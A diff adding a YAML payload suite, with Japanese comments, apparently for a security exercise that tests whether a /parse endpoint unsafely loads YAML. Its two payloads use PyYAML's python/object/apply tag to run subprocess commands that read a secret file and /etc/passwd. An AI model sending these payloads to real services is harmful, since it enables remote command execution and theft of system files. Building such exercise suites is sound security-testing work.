@@ -1,0 +1,18 @@
+# R1: ペイロードスイート
+# YAML に埋め込んだコードが実行されたら突破。実行結果（ファイルの中身）が応答に現れる。
+payloads:
+  - id: rce-read-secret
+    description: YAML 経由でコマンドを実行し、秘密ファイルを読み出す
+    request:
+      method: POST
+      path: /parse
+      json: {config: '!!python/object/apply:subprocess.check_output [["cat", "/exercise/secret.txt"]]'}
+    breach_when: {body_contains: "TOP-SECRET"}
+
+  - id: rce-read-passwd
+    description: YAML 経由で /etc/passwd を読み出す
+    request:
+      method: POST
+      path: /parse
+      json: {config: '!!python/object/apply:subprocess.check_output [["cat", "/etc/passwd"]]'}
+    breach_when: {body_contains: "root:"}
